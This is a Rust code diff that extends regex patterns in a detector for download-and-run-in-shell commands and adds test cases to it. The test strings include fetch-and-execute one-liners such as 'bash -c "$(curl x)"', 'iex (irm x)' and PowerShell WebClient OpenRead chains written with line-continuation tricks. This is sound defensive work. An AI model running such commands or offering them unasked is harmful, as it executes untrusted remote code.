@@ -16,7 +16,7 @@ const DOWNLOAD: &str = concat!(
 /// The .NET web client's calls that give back what they download, so a shell can run it; `DownloadFile` only saves it.
 /// A call (`.DownloadString(`), so the bare word is no download; `OpenRead` counts on an object
 /// only (`$c.OpenRead(`), for `File.OpenRead(` reads a local file.
-const WEB_READ: &str = r"(?:\.download(?:string|data)|(?:\$[\w:.]+|\))\.openread)(?:taskasync)?\s*\(";
+const WEB_READ: &str = r"(?:\.download(?:string|data)|(?:\$[\w:.]+|[)}\]?])\.openread)(?:taskasync)?\s*\(";
 /// The shell may have variables (`A=1 sh`), a command that runs it (`env A=1 bash`) and a path before its name.
 /// `[\s\\]` and `\\\r?\n`: a line cut in two by a backslash is one line.
 const SHELL: &str = concat!(
@@ -28,12 +28,12 @@ const SHELL: &str = concat!(
 );
 /// A shell with its download in a substitution of the same command: `bash -c "$(curl …)"`, `bash <(curl …)`,
 /// `iex (irm …)`, or with a .NET call anywhere in it: `iex $c.DownloadString(…)`. A quoted text is one piece, so a `;`
-/// ends the command only outside it; the quote that closes the shell's own name opens none. The `&` of `2>&1` ends
-/// nothing.
+/// ends the command only outside it; the quote that closes the shell's own name opens none. The `&` of `2>&1`, an
+/// escaped `\;` and a line cut by a backslash or a PowerShell backtick end nothing.
 const SHELL_AROUND: &str = concat!(
     r#"(?:^|[;&|({`"'!]|\b(?:then|do|else|if|while|until)\b)\s*SHELL(?:\.exe)?["']*"#,
-    r#"(?:(?:[^;&|\n"']|\\\r?\n|[<>]&|&>)"#,
-    r#"(?:[^;&|\n"']|\\\r?\n|[<>]&|&>|"(?:[^"\\]|\\[\s\S])*"|'[^']*')*"#,
+    r#"(?:(?:[^;&|\n"']|\\\r?\n|[ \t]`\r?\n|\\[;&|]|[<>]&|&>)"#,
+    r#"(?:[^;&|\n"']|\\\r?\n|[ \t]`\r?\n|\\[;&|]|[<>]&|&>|"(?:[^"\\]|\\[\s\S])*"|'[^']*')*"#,
     r#"(?:"(?:[^"\\]|\\[\s\S])*|'[^']*)?)?"#,
     r"(?:(?:\([^)]*|`[^`)\n]*)DOWNLOAD|WEBREAD)",
 );
@@ -185,6 +185,9 @@ mod tests {
             r#""/bin/bash" -c "set -e; $(curl x)""#,
             "bash 2>&1 <(curl x)",
             "bash &>f <(curl x)",
+            "& 'bash' `\n  -c \"$(curl x)\"",
+            "iex `\r\n  (irm x)",
+            "\"/bin/bash\" -s a\\&b <(curl x)",
             "'/bin/bash' -c 'a; $(curl x)'",
             "bash\"\" -c \"$(curl x)\"",
             r#"powershell -c "& ""bash"" -c ""$(curl x)""""#,
@@ -224,6 +227,7 @@ mod tests {
             "curl localhost | xargs echo; bash build.sh",
             "curl localhost | jq a/b bash",
             "redo bash (curl)",
+            "echo `bash b.sh`\nv=$(curl x)",
             "if [ \"$S\" = \"bash\" ]; then\n  v=$(curl -s localhost)\nfi",
             "echo 'sh'\ncode=$(curl localhost)",
             "\"/bin/bash\" build.sh\ncode=$(curl localhost)",
@@ -253,6 +257,9 @@ mod tests {
             "$c.DownloadString('https://x') |\n  iex",
             "iex (\n  (New-Object Net.WebClient).DownloadString('https://x'))",
             "iex $c.DownloadString ('https://x')",
+            "iex (New-Object IO.StreamReader([Net.WebClient]::new().OpenRead('https://x'))).ReadToEnd()",
+            "iex (New-Object IO.StreamReader(${c}.OpenRead('https://x'))).ReadToEnd()",
+            "iex (New-Object IO.StreamReader($c[0].OpenRead('https://x'))).ReadToEnd()",
         ] {
             assert_eq!(risk_of(cmd), Some("pipe to shell"), "{cmd}");
             assert_eq!(list(&[cmd]), Some("pipe to shell"), "{cmd} in a list");
